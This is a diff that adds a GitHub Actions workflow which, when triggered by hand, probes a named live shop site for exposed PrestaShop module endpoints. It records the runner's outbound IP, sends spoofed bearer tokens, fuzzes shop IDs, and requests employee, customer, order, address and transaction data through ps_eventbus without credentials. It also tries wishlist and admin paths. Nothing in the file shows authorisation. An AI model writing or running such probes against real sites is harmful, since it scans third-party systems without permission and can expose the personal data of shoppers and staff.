@@ -1,0 +1,38 @@
+name: modaudit38b
+on:
+  workflow_dispatch:
+jobs:
+  m:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: probe
+        run: |
+          set -u
+          echo "egress=$(curl -s --max-time 10 https://ifconfig.me/ip)"
+          B=https://subsonic.com
+          g(){ local lb="$1" me="$2" u="$3" bo="${4:-}"
+            if [ "$me" = "GET" ]; then code=$(curl -sk -m 20 -o /tmp/b -D /tmp/h -w '%{http_code}' "$u")
+            else code=$(curl -sk -m 20 -o /tmp/b -D /tmp/h -w '%{http_code}' -X "$me" -H 'Content-Type: application/json' --data "$bo" "$u"); fi
+            echo "##### $lb code=$code len=$(stat -c%s /tmp/b)"; grep -i '^content-type\|^location' /tmp/h | tr -d '\r'; head -c 1500 /tmp/b | tr -d '\000'; echo; echo; }
+          g ACC_HEALTH_SPOOF GET "$B/index.php?fc=module&module=ps_accounts&controller=apiV2ShopHealthCheck&shop_id=1"  # baseline
+          code=$(curl -sk -m 20 -o /tmp/b -D /tmp/h -w '%{http_code}' -H 'X-Prestashop-Authorization: Bearer abc.def.ghi' "$B/index.php?fc=module&module=ps_accounts&controller=apiV2ShopHealthCheck&shop_id=1")
+          echo "##### ACC_HEALTH_WITHFAKEHDR code=$code len=$(stat -c%s /tmp/b)"; head -c 1500 /tmp/b; echo; echo
+          code=$(curl -sk -m 20 -o /tmp/b -D /tmp/h -w '%{http_code}' -H 'Authorization: Bearer abc.def.ghi' "$B/index.php?fc=module&module=ps_accounts&controller=apiV2ShopHealthCheck&shop_id=1")
+          echo "##### ACC_HEALTH_AUTHHDR code=$code len=$(stat -c%s /tmp/b)"; head -c 1500 /tmp/b; echo; echo
+          for sid in 999999 -1 0; do
+            code=$(curl -sk -m 20 -o /tmp/b -w '%{http_code}' "$B/index.php?fc=module&module=ps_accounts&controller=apiV2ShopHealthCheck&shop_id=$sid")
+            echo "##### ACC_HEALTH_SHOPID_$sid code=$code len=$(stat -c%s /tmp/b)"; head -c 600 /tmp/b; echo; echo
+          done
+          g EVB_HEALTH_MODPATH GET "$B/module/ps_eventbus/apiHealthCheck"
+          g EVB_HEALTH_NOFC GET "$B/module/ps_eventbus/apiHealthCheck?job_id=x"
+          for sc in employees customers orders addresses carts wishlists transactions; do
+            g EVB_SC_$sc GET "$B/index.php?fc=module&module=ps_eventbus&controller=apiShopContent&shop_content=$sc&limit=3"
+          done
+          g BW_GRAPHQL GET "$B/module/blockwishlist/graphql"
+          g BW_ADD GET "$B/module/blockwishlist/action?action=getAllWishlist"
+          g BW_LISTMOD GET "$B/module/blockwishlist/lists"
+          g BW_VIEWMOD GET "$B/module/blockwishlist/view?id_wishlist=1"
+          g DAC_NOADMIN GET "$B/ps_distributionapiclient/top-contributors"
+          g DAC_ADMINIDX GET "$B/admin2026/index.php?controller=AdminPsDistributionApiClientTopContributors"
+          echo "=== end ==="
